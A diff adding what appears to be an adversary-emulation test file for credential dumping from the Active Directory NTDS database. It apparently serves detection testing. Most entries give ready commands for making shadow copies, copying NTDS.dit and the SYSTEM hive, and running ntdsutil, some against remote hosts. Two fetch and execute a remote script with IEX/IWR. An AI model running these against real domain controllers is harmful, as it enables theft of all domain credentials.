@@ -1,0 +1,73 @@
+{
+  "ID": "T1003.003",
+  "Title": "OS Credential Dumping: NTDS",
+  "Description": "This technique extracts the Active Directory database (NTDS.dit) and its associated SYSTEM registry hive, typically via Volume Shadow Copies, NTDSUtil, or low-level NTFS acquisition on a domain controller, to harvest domain account credentials.",
+  "atomic_tests": [
+    {
+      "title": "Create Volume Shadow Copy with vssadmin",
+      "auto_generated_guid": "dcebead7-6c28-4b4b-bf3c-79deb1b1fc7f",
+      "description": "Creates a Volume Shadow Copy of a drive using vssadmin to later extract the locked NTDS.dit file.",
+      "command": "vssadmin.exe create shadow /for=#{drive_letter}"
+    },
+    {
+      "title": "Copy NTDS.dit from Volume Shadow Copy",
+      "auto_generated_guid": "c6237146-9ea6-4711-85c9-c56d263a6b03",
+      "description": "Copies the NTDS.dit Active Directory database and SYSTEM registry hive out of an existing Volume Shadow Copy.",
+      "command": "copy #{vsc_name}\\Windows\\NTDS\\NTDS.dit #{extract_path}\\ntds.dit\ncopy #{vsc_name}\\Windows\\System32\\config\\SYSTEM #{extract_path}\\VSC_SYSTEM_HIVE\nreg save HKLM\\SYSTEM #{extract_path}\\SYSTEM_HIVE"
+    },
+    {
+      "title": "Dump Active Directory Database with NTDSUtil",
+      "auto_generated_guid": "2364e33d-ceab-4641-8468-bfb1d7cc2723",
+      "description": "Uses NTDSUtil's Install From Media (IFM) feature to dump a full copy of the Active Directory database.",
+      "command": "mkdir #{output_folder}\nntdsutil \"ac i ntds\" \"ifm\" \"create full #{output_folder}\" q q"
+    },
+    {
+      "title": "Create Volume Shadow Copy with WMI",
+      "auto_generated_guid": "224f7de0-8f0a-4a94-b5d8-989b036c86da",
+      "description": "Creates a Volume Shadow Copy of a drive using WMI to later extract the locked NTDS.dit file.",
+      "command": "wmic shadowcopy call create Volume=#{drive_letter}"
+    },
+    {
+      "title": "Create Volume Shadow Copy remotely with WMI",
+      "auto_generated_guid": "d893459f-71f0-484d-9808-ec83b2b64226",
+      "description": "Remotely creates a Volume Shadow Copy on a target domain controller using WMI.",
+      "command": "wmic /node:\"#{target_host}\" shadowcopy call create Volume=#{drive_letter}"
+    },
+    {
+      "title": "Create Volume Shadow Copy remotely (WMI) with esentutl",
+      "auto_generated_guid": "21c7bf80-3e8b-40fa-8f9d-f5b194ff2865",
+      "description": "Remotely creates a Volume Shadow Copy via WMI and uses esentutl to copy NTDS.dit out of it.",
+      "command": "wmic /node:\"#{target_host}\" process call create \"cmd.exe /c esentutl.exe /y /vss #{source_path} /d #{target_path}\""
+    },
+    {
+      "title": "Create Volume Shadow Copy with Powershell",
+      "auto_generated_guid": "542bb97e-da53-436b-8e43-e0a7d31a6c24",
+      "description": "Creates a Volume Shadow Copy of a drive using PowerShell's WMI shadow copy class.",
+      "command": "(gwmi -list win32_shadowcopy).Create('#{drive_letter}','ClientAccessible')"
+    },
+    {
+      "title": "Create Symlink to Volume Shadow Copy",
+      "auto_generated_guid": "21748c28-2793-4284-9e07-d6d028b66702",
+      "description": "Creates a symlink to a Volume Shadow Copy to allow direct, repeated access to the locked NTDS.dit file.",
+      "command": "vssadmin.exe create shadow /for=#{drive_letter}\nmklink /D #{symlink_path} \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1"
+    },
+    {
+      "title": "Create Volume Shadow Copy with diskshadow",
+      "auto_generated_guid": "b385996c-0e7d-4e27-95a4-aca046b119a7",
+      "description": "Creates a Volume Shadow Copy using diskshadow.exe as an alternative to vssadmin for extracting NTDS.dit.",
+      "command": "mkdir c:\\exfil\ndiskshadow.exe /s #{filename}"
+    },
+    {
+      "title": "Copy NTDS in low level NTFS acquisition via MFT parsing",
+      "auto_generated_guid": "f57cb283-c131-4e2f-8a6c-363d575748b2",
+      "description": "Uses the UnderlayCopy tool's MFT parsing mode to copy the locked NTDS.dit and SYSTEM hive at a low NTFS level.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR #{script_url} -UseBasicParsing)\nUnderlay-Copy -Mode MFT -SourceFile C:\\Windows\\NTDS\\ntds.dit -DestinationFile #{extract_path}\\ntds.dit\nUnderlay-Copy -Mode MFT -SourceFile C:\\Windows\\System32\\config\\SYSTEM -DestinationFile #{extract_path}\\SYSTEM_HIVE"
+    },
+    {
+      "title": "Copy NTDS in low level NTFS acquisition via fsutil",
+      "auto_generated_guid": "c7be89f7-5d06-4321-9f90-8676a77e0502",
+      "description": "Uses the UnderlayCopy tool's metadata/fsutil mode to copy the locked NTDS.dit and SYSTEM hive at a low NTFS level.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR #{script_url} -UseBasicParsing)\nUnderlay-Copy -Mode Metadata -SourceFile C:\\Windows\\NTDS\\ntds.dit -DestinationFile #{extract_path}\\ntds.dit\nUnderlay-Copy -Mode Metadata -SourceFile C:\\Windows\\System32\\config\\SYSTEM -DestinationFile #{extract_path}\\SYSTEM_HIVE"
+    }
+  ]
+}
